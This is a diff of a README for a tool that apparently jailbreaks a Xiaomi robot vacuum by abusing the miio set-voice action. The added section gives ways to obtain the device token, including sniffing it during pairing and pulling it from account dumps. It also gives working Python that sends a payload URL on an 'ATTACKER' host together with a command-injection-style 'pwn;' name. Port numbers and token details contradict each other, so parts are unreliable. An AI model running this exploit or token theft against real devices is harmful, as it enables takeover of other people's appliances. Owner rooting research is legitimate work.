@@ -27,12 +27,50 @@ through the Mi Home LAN protocol (miio) using the factory `set-voice` action.
 ## 2. Prerequisites
 
 - Robot and PC on the same LAN (IPv4, robot reachable).
-- The device **miio token** (32 hex chars). Extract it from the Mi Home app
-  (Settings → LAN control, or via the Mi Home key-extraction tools — the token
-  never changes and survives factory resets of the account).
 - Python 3 + `python-miio` (0.5.x): `pip install python-miio==0.5.12`
 - `ssh-keygen` (an RSA 2048 client key; dropbear 2017.75 on the robot does not
   speak rsa-sha2 or ed25519 client keys).
+
+### 2.1 Talking to the robot (miio)
+
+The robot speaks the Mi Home **miio** protocol on **UDP 54321** — encrypted
+with the device token, no cloud needed. That single token is the only secret
+you need; with it you control the vacuum and fire the jailbreak action.
+
+**Getting the token** (pick whichever applies):
+
+- Mi Home app → device → settings (pencil, top-right) → about the lamp/lan
+  control, or export via a Mi Home token-extractor (the token is stable and
+  survives account re-pairing; it only changes on a full device reset).
+- Sniff it: the token travels in cleartext inside the miio hello on UDP 5432
+  during first pairing — `tcpdump -i any udp port 5432` while the robot joins
+  WiFi.
+- If you already have a rooted Mi Home account dump / miIO cloud API access,
+  the token is per-device under `did`/`token`.
+
+**Direct connection** (no cloud, LAN only):
+
+```python
+from miio import Device
+dev = Device("<ROBOT_IP>", "<32-hex-token>", timeout=8)
+
+# state: 8.1 errors, 8.2 state, 8.26 current voice
+dev.send("get_properties", [
+    {"did": "8-1",  "siid": 8, "piid": 1},
+    {"did": "8-2",  "siid": 8, "piid": 2},
+    {"did": "8-26", "siid": 8, "piid": 26},
+])
+
+# the jailbreak vector — action siid=8 aiid=12 (set-voice)
+import base64, json
+arg = json.dumps({"Url": base64.b64encode(b"http://ATTACKER:8099/vp/").decode(),
+                  "Name": "pwn;..."}, separators=(",", ":"))
+dev.send("action", {"did": "call-8-12", "siid": 8, "aiid": 12,
+                    "in": [{"piid": 27, "value": arg}]})
+```
+
+`pwn.py` wraps all of this; you normally only hand it the IP and a
+`--token-file` containing the 32-hex token.
 
 ## 3. One-shot jailbreak
 
